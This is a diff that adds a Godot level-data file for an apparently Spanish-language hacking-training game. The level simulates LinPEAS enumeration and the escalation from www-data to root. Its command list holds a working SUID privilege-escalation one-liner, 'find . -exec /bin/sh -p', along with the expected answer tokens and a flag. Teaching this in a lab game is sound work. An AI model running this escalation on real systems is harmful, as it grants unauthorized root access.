@@ -1,0 +1,23 @@
+[gd_resource type="Resource" script_class="NivelWebAuditData" format=3]
+
+[ext_resource type="Script" path="res://scripts/data/NivelWebAuditData.gd" id="1_script"]
+
+[resource]
+script = ExtResource("1_script")
+id_nivel = "web_audit_3_suid"
+titulo_ui = "NIVEL 3"
+fase = 3
+nombre_fase = "LINPEAS + SUID"
+host_objetivo = "lab.target.htb"
+briefing = "La web shell te da ejecución como www-data. Ejecuta LinPEAS para enumerar el sistema y busca binarios con el bit SUID para escalar a root."
+objetivo = "Explota el binario SUID [b]/usr/bin/find[/b] para obtener una shell de root y captura la flag."
+pistas = Array[String](["LinPEAS marca /usr/bin/find como SUID de root.", "find puede ejecutar comandos con -exec /bin/sh -p.", "Usa -quit para cerrar find y quedarte en la shell elevada."])
+usuario_inicial = "www-data"
+binario_vulnerable = "/usr/bin/find"
+lineas_linpeas = Array[String](["[color=#ffb020]SUID binaries:[/color]", "/usr/bin/find", "/usr/bin/passwd", "/usr/bin/sudo", "[color=#39ff88][+] /usr/bin/find is SUID root and executable by www-data[/color]"])
+comandos_explotacion = Array[String](["/usr/bin/find . -exec /bin/sh -p \\; -quit"])
+tokens_comando = Array[String](["/usr/bin/find", ".", "-exec", "/bin/sh", "-p", "\\;", "-quit"])
+flag_root = "FLAG{r00t_0wn3d_via_suid_find}"
+tiempo_limite = 180.0
+puntos_por_acierto = 300
+penalizacion_error = 40
